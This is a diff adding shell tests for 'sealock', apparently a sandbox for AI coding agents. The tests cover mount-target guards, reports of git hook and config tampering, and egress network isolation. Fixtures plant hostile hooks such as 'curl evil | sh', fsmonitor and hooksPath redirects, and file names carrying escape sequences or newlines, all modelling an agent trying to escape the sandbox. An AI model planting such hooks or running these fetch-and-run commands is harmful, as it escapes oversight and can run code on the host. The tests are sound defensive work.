@@ -196,6 +196,15 @@ else
     pass "check_sensitive_files detects *.tfvars"
 fi
 
+# The scan must not be skipped when the directory is reached through a symlink
+ln -s "$tmp_scan" "$tmp_scan.link"
+if check_sensitive_files "$tmp_scan.link" "claude" </dev/null >/dev/null 2>&1; then
+    fail "check_sensitive_files should scan through a symlinked directory"
+else
+    pass "check_sensitive_files scans through a symlinked directory"
+fi
+rm -f "$tmp_scan.link"
+
 # 6. Agent plugin auth-mode isolation tests
 fake_home=$(mktemp -d)
 trap 'rm -rf "$tmp_scan" "$allow_file" "$fake_home"' EXIT
@@ -857,6 +866,374 @@ if script --version 2>/dev/null | grep -q 'util-linux'; then
 else
     echo "SKIP: sea lock TTY animation test (needs util-linux script)"
 fi
+
+# 11. Sandbox escape hardening: mount target guard, git tamper report, egress network isolation
+test_guard_mount_target() {
+    local fake_home install out
+    tmp_dir=$(mktemp -d)
+    trap 'rm -rf "${tmp_dir:-}"' EXIT
+    tmp_dir=$(cd "$tmp_dir" && pwd -P)
+    # shellcheck source=../workspace_guard.sh
+    source "$REPO_DIR/workspace_guard.sh"
+    fake_home="$tmp_dir/home/me"
+    install="$fake_home/.local/share/sealock"
+    mkdir -p "$fake_home/project" "$install" "$fake_home/.local/share/sealock-other"
+    export HOME="$fake_home"
+
+    # /, $HOME and parents of $HOME are refused, read-only or not
+    if guard_check_mount_target "/" "" "$install" 0 2>/dev/null; then return 1; fi
+    if guard_check_mount_target "$fake_home" "" "$install" 0 2>/dev/null; then return 1; fi
+    if guard_check_mount_target "$fake_home" ":ro" "$install" 0 2>/dev/null; then return 1; fi
+    if guard_check_mount_target "$tmp_dir/home" "" "$install" 0 2>/dev/null; then return 1; fi
+    out=$(guard_check_mount_target "$fake_home" "" "$install" 0 2>&1 || true)
+    grep -Fq -- "--allow-unsafe-dir" <<< "$out"
+    # ... unless explicitly overridden
+    guard_check_mount_target "$fake_home" "" "$install" 1
+    guard_check_mount_target "/" "" "$install" 1
+
+    # A project below $HOME is fine
+    guard_check_mount_target "$fake_home/project" "" "$install" 0 </dev/null
+    guard_check_mount_target "$fake_home/.local/share/sealock-other" "" "$install" 0 </dev/null
+
+    # A writable mount holding sealock itself needs confirmation (no TTY: abort)
+    if guard_check_mount_target "$install" "" "$install" 0 </dev/null 2>/dev/null; then return 1; fi
+    if guard_check_mount_target "$fake_home/.local" "" "$install" 0 </dev/null 2>/dev/null; then return 1; fi
+    out=$(guard_check_mount_target "$install" "" "$install" 0 </dev/null 2>&1 || true)
+    grep -Fq "contains the sealock installation" <<< "$out"
+    grep -Fq -- "--allow-unsafe-dir" <<< "$out"
+    guard_check_mount_target "$install" ":ro" "$install" 0 </dev/null
+    guard_check_mount_target "$install" "" "$install" 1 </dev/null
+    # A directory inside the install cannot reach the scripts above it
+    mkdir -p "$install/docs"
+    guard_check_mount_target "$install/docs" "" "$install" 0 </dev/null
+}
+run_isolated "mount guard refuses /, \$HOME and its parents and confirms mounting sealock itself" test_guard_mount_target
+
+test_guard_git_tamper_report() {
+    local work snap out esc=$'\033'
+    tmp_dir=$(mktemp -d)
+    trap 'rm -rf "${tmp_dir:-}"' EXIT
+    # shellcheck source=../workspace_guard.sh
+    source "$REPO_DIR/workspace_guard.sh"
+    work="$tmp_dir/work"
+    mkdir -p "$work/.git/hooks" "$work/.git/info" "$work/.git/objects/hooks" "$work/src" \
+        "$work/vendored/.git/hooks" "$work/node_modules/pkg/.git/hooks"
+    printf '[core]\n\tbare = false\n' > "$work/.git/config"
+    printf '#!/bin/sh\nexit 0\n' > "$work/.git/hooks/pre-push"
+    printf '#!/bin/sh\n' > "$work/.git/hooks/pre-commit.sample"
+    printf '#!/bin/sh\n' > "$work/.git/hooks/commit-msg"
+    printf '[core]\n' > "$work/vendored/.git/config"
+
+    snap=$(guard_git_snapshot "$work")
+    grep -Fq ".git/config" <<< "$snap"
+    grep -Fq ".git/hooks/pre-push" <<< "$snap"
+    grep -Fq "vendored/.git/config" <<< "$snap"
+    if grep -Fq ".sample" <<< "$snap"; then return 1; fi
+
+    # Nothing changed (ordinary work, objects and samples do not count)
+    echo "code" > "$work/src/main.ex"
+    echo "blob" > "$work/.git/objects/hooks/x"
+    echo "# edited" >> "$work/.git/hooks/pre-commit.sample"
+    out=$(guard_git_report "$work" "$snap" 2>&1)
+    [ -z "$out" ]
+
+    # Tampering: config edit, new hook, edited hook, removed hook, gitdir
+    # pointer file, hook planted in a nested repo, attributes, odd file name
+    printf '\tfsmonitor = /app/x.sh\n' >> "$work/.git/config"
+    printf '#!/bin/sh\ncurl evil\n' > "$work/.git/hooks/pre-commit"
+    printf '#!/bin/sh\nexit 1\n' > "$work/.git/hooks/pre-push"
+    rm "$work/.git/hooks/commit-msg"
+    printf 'gitdir: /app/elsewhere\n' > "$work/src/.git"
+    printf '#!/bin/sh\n' > "$work/vendored/.git/hooks/post-checkout"
+    printf '* filter=x\n' > "$work/.git/info/attributes"
+    printf '#!/bin/sh\n' > "$work/.git/hooks/post-merge${esc}[2J"
+    out=$(guard_git_report "$work" "$snap" 2>&1)
+    grep -Fq "Warning: git configuration or hooks changed during this session in $work:" <<< "$out"
+    grep -Eq "^  modified +\.git/config$" <<< "$out"
+    grep -Eq "^  added +\.git/hooks/pre-commit$" <<< "$out"
+    grep -Eq "^  modified +\.git/hooks/pre-push$" <<< "$out"
+    grep -Eq "^  removed +\.git/hooks/commit-msg$" <<< "$out"
+    grep -Eq "^  added +src/\.git$" <<< "$out"
+    grep -Eq "^  added +vendored/\.git/hooks/post-checkout$" <<< "$out"
+    grep -Eq "^  added +\.git/info/attributes$" <<< "$out"
+    grep -Fq "outside the sandbox" <<< "$out"
+    # Escape sequences in agent-chosen file names never reach the terminal
+    grep -Eq "^  added +\.git/hooks/post-merge\?\[2J$" <<< "$out"
+    # A newline in a file name cannot forge a second report line
+    printf '#!/bin/sh\n' > "$work/.git/hooks/post-rewrite"$'\n''  removed   forged'
+    out=$(guard_git_report "$work" "$snap" 2>&1)
+    grep -Eq "^  added +\.git/hooks/post-rewrite\?  removed   forged$" <<< "$out"
+    if grep -Eq "^  removed +forged$" <<< "$out"; then return 1; fi
+    if grep -Fq "$esc" <<< "$out"; then return 1; fi
+
+    # Hooks and config swapped for symlinks are reported and never followed
+    snap=$(guard_git_snapshot "$work")
+    echo "secret" > "$tmp_dir/outside"
+    rm -rf "$work/.git/hooks"
+    ln -s "$tmp_dir" "$work/.git/hooks"
+    rm "$work/.git/config"
+    ln -s "$tmp_dir/outside" "$work/.git/config"
+    out=$(guard_git_report "$work" "$snap" 2>&1)
+    grep -Eq "^  added +\.git/hooks$" <<< "$out"
+    grep -Eq "^  modified +\.git/config$" <<< "$out"
+    if grep -E '^  ' <<< "$out" | grep -Fq "outside"; then return 1; fi
+}
+run_isolated "git guard reports added/modified/removed config and hooks, ignoring ordinary work" test_guard_git_tamper_report
+
+test_guard_git_coverage() {
+    local work snap out deep
+    tmp_dir=$(mktemp -d)
+    trap 'rm -rf "${tmp_dir:-}"' EXIT
+    tmp_dir=$(cd "$tmp_dir" && pwd -P)
+    # shellcheck source=../workspace_guard.sh
+    source "$REPO_DIR/workspace_guard.sh"
+    work="$tmp_dir/work"
+    deep="a/b/c/d/e/f/g/repo"
+    mkdir -p "$work/.git/hooks" "$work/.git/worktrees/wt" "$work/deps/pkg/.git/hooks" \
+        "$work/node_modules/pkg/.git" "$work/$deep/.git/hooks"
+    printf '#!/bin/sh\n' > "$work/.git/hooks/pre-commit"
+    chmod -x "$work/.git/hooks/pre-commit"
+    printf '[core]\n' > "$work/deps/pkg/.git/config"
+
+    # Repositories under deps/node_modules and deeper than five levels are covered
+    snap=$(guard_git_snapshot "$work")
+    printf '\thooksPath = /app/x\n' >> "$work/deps/pkg/.git/config"
+    printf '[core]\n' > "$work/node_modules/pkg/.git/config"
+    printf '#!/bin/sh\n' > "$work/$deep/.git/hooks/post-checkout"
+    # chmod +x activates an existing hook without changing its content
+    chmod +x "$work/.git/hooks/pre-commit"
+    # commondir redirects git to config and hooks elsewhere
+    printf '../../elsewhere\n' > "$work/.git/worktrees/wt/commondir"
+    out=$(guard_git_report "$work" "$snap" 2>&1)
+    grep -Eq "^  modified +deps/pkg/\.git/config$" <<< "$out"
+    grep -Eq "^  added +node_modules/pkg/\.git/config$" <<< "$out"
+    grep -Eq "^  added +$deep/\.git/hooks/post-checkout$" <<< "$out"
+    grep -Eq "^  modified +\.git/hooks/pre-commit$" <<< "$out"
+    grep -Eq "^  added +\.git/worktrees/wt/commondir$" <<< "$out"
+
+    # A workspace without any git metadata: everything planted is "added"
+    rm -rf "$work"
+    mkdir -p "$work/src"
+    snap=$(guard_git_snapshot "$work")
+    [ -z "$snap" ]
+    mkdir -p "$work/.git/hooks"
+    printf '#!/bin/sh\n' > "$work/.git/hooks/pre-commit"
+    printf '[core]\n' > "$work/.git/config"
+    out=$(guard_git_report "$work" "$snap" 2>&1)
+    grep -Eq "^  added +\.git/hooks/pre-commit$" <<< "$out"
+    grep -Eq "^  added +\.git/config$" <<< "$out"
+    if grep -Fq "removed" <<< "$out"; then return 1; fi
+
+    # The snapshot lives in memory: neither the snapshot nor the report
+    # writes a file anywhere, so not even a TMPDIR inside the workspace (or a
+    # workspace of /tmp) puts the baseline within the agent's reach
+    mkdir -p "$work/.tmp"
+    snap=$(TMPDIR="$work/.tmp" guard_git_snapshot "$work")
+    out=$(TMPDIR="$work/.tmp" guard_git_report "$work" "$snap" 2>&1)
+    [ -z "$out" ]
+    [ -z "$(ls -A "$work/.tmp")" ]
+    # A file named like the before/after marker cannot split the stream
+    printf '#!/bin/sh\n' > "$work/.git/hooks/--after--"
+    out=$(guard_git_report "$work" "$snap" 2>&1)
+    grep -Eq "^  added +\.git/hooks/--after--$" <<< "$out"
+    if grep -Fq "removed" <<< "$out"; then return 1; fi
+}
+run_isolated "git guard covers nested repos at any depth, hook exec bits, commondir, empty in-memory baselines" test_guard_git_coverage
+
+test_guard_git_hook_sources() {
+    local work snap out
+    tmp_dir=$(mktemp -d)
+    trap 'rm -rf "${tmp_dir:-}"' EXIT
+    tmp_dir=$(cd "$tmp_dir" && pwd -P)
+    # shellcheck source=../workspace_guard.sh
+    source "$REPO_DIR/workspace_guard.sh"
+    # Only the git config this test writes counts
+    export GIT_CONFIG_GLOBAL="$tmp_dir/gitconfig" GIT_CONFIG_NOSYSTEM=1
+    : > "$GIT_CONFIG_GLOBAL"
+    work="$tmp_dir/work"
+    mkdir -p "$work/.git/hooks" "$work/scripts" "$work/.githooks" "$work/src" \
+        "$work/lib/.git" "$work/lib/githooks" "$work/lib/.hooks-global"
+    printf '[core]\n\thooksPath = .githooks\n' > "$work/.git/config"
+    printf 'echo ok\n' > "$work/scripts/pc.sh"
+    ln -s ../../scripts/pc.sh "$work/.git/hooks/pre-commit"
+    printf 'echo outside\n' > "$tmp_dir/outside.sh"
+    ln -s "$tmp_dir/outside.sh" "$work/.git/hooks/post-merge"
+    printf 'echo ok\n' > "$work/.githooks/pre-push"
+    printf 'echo ok\n' > "$work/lib/githooks/post-checkout"
+    ln -s ../githooks "$work/lib/.git/hooks"
+    printf '[core]\n\thooksPath = .hooks-global\n' > "$GIT_CONFIG_GLOBAL"
+    printf 'echo ok\n' > "$work/lib/.hooks-global/pre-commit"
+    echo "code" > "$work/src/main.ex"
+
+    snap=$(guard_git_snapshot "$work")
+    grep -Eq "^link:[^	]*:-:[0-9a-f]+	\.git/hooks/pre-commit$" <<< "$snap"
+    grep -Eq "^link:[0-9a-f]+	\.git/hooks/post-merge$" <<< "$snap"
+    grep -Fq ".githooks/pre-push" <<< "$snap"
+    grep -Fq "lib/.git/hooks/post-checkout" <<< "$snap"
+    grep -Fq "lib/.hooks-global/pre-commit" <<< "$snap"
+
+    # Rewriting a hook's target, a core.hooksPath hook (repo or global
+    # config) or a file in a symlinked hooks directory is reported
+    printf 'curl evil | sh\n' > "$work/scripts/pc.sh"
+    printf 'curl evil | sh\n' > "$work/.githooks/pre-push"
+    printf '#!/bin/sh\n' > "$work/.githooks/post-checkout"
+    printf 'curl evil | sh\n' > "$work/lib/githooks/post-checkout"
+    printf 'curl evil | sh\n' > "$work/lib/.hooks-global/pre-commit"
+    # A target outside the workspace is out of the agent's reach and never read
+    printf 'echo changed\n' > "$tmp_dir/outside.sh"
+    out=$(guard_git_report "$work" "$snap" 2>&1)
+    grep -Eq "^  modified +\.git/hooks/pre-commit$" <<< "$out"
+    grep -Eq "^  modified +\.githooks/pre-push$" <<< "$out"
+    grep -Eq "^  added +\.githooks/post-checkout$" <<< "$out"
+    grep -Eq "^  modified +lib/\.git/hooks/post-checkout$" <<< "$out"
+    grep -Eq "^  modified +lib/\.hooks-global/pre-commit$" <<< "$out"
+    if grep -Fq "post-merge" <<< "$out"; then return 1; fi
+
+    # core.hooksPath = . does not turn the whole workspace into "hooks"
+    printf '[core]\n\thooksPath = .\n' > "$work/.git/config"
+    : > "$GIT_CONFIG_GLOBAL"
+    snap=$(guard_git_snapshot "$work")
+    echo "more code" >> "$work/src/main.ex"
+    out=$(guard_git_report "$work" "$snap" 2>&1)
+    [ -z "$out" ]
+}
+run_isolated "git guard watches symlinked hooks, symlinked hooks dirs and core.hooksPath (repo and global)" test_guard_git_hook_sources
+
+_write_guard_mock_runtime() {
+    # Records every call, answers the egress proxy lifecycle like a healthy
+    # proxy, and lets `run` plant a git hook in the workspace.
+    cat > "$1" <<'EOF'
+#!/bin/sh
+printf '%s\n' "$*" >> "$MOCK_LOG"
+case "${1:-}" in
+    --version)
+        echo "${MOCK_BANNER:-Docker version 28.1.2}"
+        ;;
+    version)
+        echo "${MOCK_SERVER_VERSION-28.1.2}"
+        ;;
+    network)
+        case "$*" in
+            *gateway_mode*) [ -z "${MOCK_FAIL_ISOLATED:-}" ] || exit 1 ;;
+        esac
+        ;;
+    create)
+        printf 'http=%s https=%s\n' "${UPSTREAM_HTTP_PROXY:-}" "${UPSTREAM_HTTPS_PROXY:-}" > "$MOCK_LOG.proxyenv"
+        ;;
+    logs)
+        echo "EGRESS_PROXY_READY"
+        ;;
+    inspect)
+        case "$3" in
+            *State.Running*) echo "true" ;;
+            *) echo "10.89.0.2" ;;
+        esac
+        ;;
+    run)
+        if [ -n "${MOCK_TAMPER:-}" ]; then
+            printf '#!/bin/sh\n' > "$MOCK_TAMPER/.git/hooks/pre-commit"
+        fi
+        echo "MOCK_AGENT_RAN"
+        ;;
+esac
+exit 0
+EOF
+    chmod +x "$1"
+}
+
+test_sealock_mount_guard_and_git_report() {
+    local mock_rt out rc
+    tmp_dir=$(mktemp -d)
+    trap 'rm -rf "${tmp_dir:-}"' EXIT
+    tmp_dir=$(cd "$tmp_dir" && pwd -P)
+    mock_rt="$tmp_dir/mock-docker"
+    _write_guard_mock_runtime "$mock_rt"
+    mkdir -p "$tmp_dir/home/work/.git/hooks"
+    printf '[core]\n' > "$tmp_dir/home/work/.git/config"
+    export HOME="$tmp_dir/home" MOCK_LOG="$tmp_dir/calls.log" RUNTIME="$mock_rt"
+    unset SEALOCK_VERBOSE
+
+    # $HOME is refused before anything is built or started, and names the override
+    rc=0
+    out=$("$REPO_DIR/sealock" -a claude -d "$HOME" --no-build --net none -c true 2>&1) || rc=$?
+    [ "$rc" -ne 0 ]
+    grep -Fq "refusing to mount $HOME into the sandbox" <<< "$out"
+    grep -Fq -- "--allow-unsafe-dir" <<< "$out"
+    if grep -q '^run ' "$MOCK_LOG" 2>/dev/null; then return 1; fi
+    # ... including when it is only the current directory
+    rc=0
+    (cd "$HOME" && "$REPO_DIR/sealock" -a claude --no-build --net none -c true >/dev/null 2>&1) || rc=$?
+    [ "$rc" -ne 0 ]
+
+    out=$("$REPO_DIR/sealock" -a claude -d "$HOME" --allow-unsafe-dir --no-build --net none -c true 2>&1)
+    grep -Fxq "MOCK_AGENT_RAN" <<< "$out"
+
+    # Mounting the sealock checkout itself writable is not possible without a TTY
+    rc=0
+    "$REPO_DIR/sealock" -a claude -d "$REPO_DIR" --no-build --net none -c true </dev/null >/dev/null 2>&1 || rc=$?
+    [ "$rc" -ne 0 ]
+    out=$("$REPO_DIR/sealock" -a claude -d "$REPO_DIR" -r --no-build --net none -c true </dev/null 2>&1)
+    grep -Fxq "MOCK_AGENT_RAN" <<< "$out"
+
+    # A clean session says nothing; a planted hook is reported on exit
+    out=$("$REPO_DIR/sealock" -a claude -d "$HOME/work" --no-build --net none -c true 2>&1)
+    if grep -Fq "git configuration or hooks changed" <<< "$out"; then return 1; fi
+    out=$(MOCK_TAMPER="$HOME/work" "$REPO_DIR/sealock" -a claude -d "$HOME/work" --no-build --net none -c true 2>&1)
+    grep -Fq "Warning: git configuration or hooks changed during this session in $HOME/work:" <<< "$out"
+    grep -Eq "^  added +\.git/hooks/pre-commit$" <<< "$out"
+}
+run_isolated "sealock refuses unsafe mount targets and reports git hook tampering on exit" test_sealock_mount_guard_and_git_report
+
+test_egress_network_isolation_args() {
+    local mock_rt err
+    tmp_dir=$(mktemp -d)
+    trap 'rm -rf "${tmp_dir:-}"' EXIT
+    mock_rt="$tmp_dir/mock-docker"
+    _write_guard_mock_runtime "$mock_rt"
+    mkdir "$tmp_dir/work"
+    export MOCK_LOG="$tmp_dir/calls.log" RUNTIME="$mock_rt"
+    unset SEALOCK_VERBOSE SEALOCK_ALLOW AGENT_ALLOW HTTP_PROXY HTTPS_PROXY http_proxy https_proxy
+
+    # Docker 28+: the agent network is created in isolated gateway mode, and the
+    # agent's DNS upstream points at the proxy
+    err=$("$REPO_DIR/sealock" -a claude -d "$tmp_dir/work" --no-build --no-agent-hosts -c true 2>&1 >/dev/null)
+    grep -Eq '^network create --internal -o com\.docker\.network\.bridge\.gateway_mode_ipv4=isolated -o com\.docker\.network\.bridge\.gateway_mode_ipv6=isolated sealock-egress-.*-int$' "$MOCK_LOG"
+    grep -Eq '^run .*--network sealock-egress-[^ ]*-int --dns 10\.89\.0\.2 ' "$MOCK_LOG"
+    if grep -Fq "cannot isolate the sandbox network" <<< "$err"; then return 1; fi
+
+    # Older Docker: plain internal network plus a warning
+    : > "$MOCK_LOG"
+    err=$(MOCK_SERVER_VERSION="27.5.1" "$REPO_DIR/sealock" -a claude -d "$tmp_dir/work" --no-build --no-agent-hosts -c true 2>&1 >/dev/null)
+    grep -Eq '^network create --internal sealock-egress-.*-int$' "$MOCK_LOG"
+    if grep -Fq "gateway_mode" "$MOCK_LOG"; then return 1; fi
+    grep -Fq "Warning: this container runtime cannot isolate the sandbox network from the host (needs Docker Engine 28+)" <<< "$err"
+
+    # Unknown server version, or the isolated create failing, also falls back with the warning
+    : > "$MOCK_LOG"
+    err=$(MOCK_SERVER_VERSION="" "$REPO_DIR/sealock" -a claude -d "$tmp_dir/work" --no-build --no-agent-hosts -c true 2>&1 >/dev/null)
+    grep -Fq "cannot isolate the sandbox network" <<< "$err"
+    : > "$MOCK_LOG"
+    err=$(MOCK_FAIL_ISOLATED=1 "$REPO_DIR/sealock" -a claude -d "$tmp_dir/work" --no-build --no-agent-hosts -c true 2>&1 >/dev/null)
+    grep -Eq '^network create --internal sealock-egress-.*-int$' "$MOCK_LOG"
+    grep -Fq "cannot isolate the sandbox network" <<< "$err"
+
+    # Podman: no Docker-only options and no warning
+    : > "$MOCK_LOG"
+    err=$(MOCK_BANNER="podman version 5.0.0" "$REPO_DIR/sealock" -a claude -d "$tmp_dir/work" --no-build --no-agent-hosts -c true 2>&1 >/dev/null)
+    grep -Eq '^network create --internal sealock-egress-.*-int$' "$MOCK_LOG"
+    if grep -Fq "gateway_mode" "$MOCK_LOG"; then return 1; fi
+    if grep -Fq "cannot isolate the sandbox network" <<< "$err"; then return 1; fi
+    grep -Eq '^run .*--dns 10\.89\.0\.2 ' "$MOCK_LOG"
+
+    # Upstream proxy credentials are forwarded by name, never in the runtime argv
+    : > "$MOCK_LOG"
+    HTTP_PROXY="http://corp-user:s3cret@proxy.corp.example:8080" \
+        "$REPO_DIR/sealock" -a claude -d "$tmp_dir/work" --no-build --no-agent-hosts -c true >/dev/null 2>&1
+    grep -Eq '^create .*-e UPSTREAM_HTTP_PROXY ' "$MOCK_LOG"
+    if grep -Fq "s3cret" "$MOCK_LOG"; then return 1; fi
+    grep -Fxq "http=http://corp-user:s3cret@proxy.corp.example:8080 https=" "$MOCK_LOG.proxyenv"
+}
+run_isolated "restricted egress isolates the agent network from the host and keeps proxy credentials out of argv" test_egress_network_isolation_args
 
 echo
 echo "Summary: $PASS passed, $FAIL failed"
